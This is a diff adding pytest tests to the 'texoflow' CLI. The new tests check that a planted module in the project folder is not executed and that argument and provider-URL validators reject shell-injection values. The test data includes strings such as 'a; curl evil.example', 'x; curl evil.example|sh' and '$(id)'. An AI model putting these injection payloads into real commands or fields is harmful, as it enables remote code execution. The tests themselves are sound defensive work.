@@ -13,8 +13,9 @@ import pytest
 from tests.cli.conftest import Texo
 from texoflow import Agent, RunError, load
 from texoflow.cli import _reader_gone
+from texoflow.cli.commands import _argument
 from texoflow.errors import SpecError
-from texoflow.project import Project
+from texoflow.project import Project, ProviderConfig
 from texoflow.security.secrets import set_secret
 
 
@@ -143,3 +144,27 @@ def test_only_a_closed_pipe_ends_quietly(monkeypatch: pytest.MonkeyPatch, tmp_pa
     with (tmp_path / "out").open("w", encoding="utf-8") as file:
         monkeypatch.setattr(sys, "stdout", file)
         assert _reader_gone(OSError(errno.EPIPE, "gone"))
+
+
+def test_a_module_in_the_project_is_not_run_by_lint(tmp_path: Path) -> None:
+    (tmp_path / "typer.py").write_text("print('ran')\nraise SystemExit(9)\n", encoding="utf-8")
+    done = subprocess.run(
+        [sys.executable, "-m", "texoflow", "--version"],
+        cwd=tmp_path,
+        capture_output=True,
+        text=True,
+        check=False,
+    )
+    assert (done.returncode, "ran" in done.stdout) == (0, False), done.stderr
+
+
+@pytest.mark.parametrize("name", ["a; curl evil.example", "a$(id)", "a`id`", 'a" & b', "-x"])
+def test_a_command_to_copy_holds_nothing_a_shell_would_run(name: str) -> None:
+    assert _argument(name) == "<name>"
+    assert (_argument("my flow"), _argument("flow")) == ('"my flow"', "flow")
+
+
+@pytest.mark.parametrize("host", ["x; curl evil.example|sh", "a$(id).example.com", "`id`"])
+def test_a_provider_address_is_a_plain_host(host: str) -> None:
+    with pytest.raises(ValueError, match="plain host name"):
+        ProviderConfig(kind="openai_compat", base_url=f"https://{host}", api_key="secret:openai")
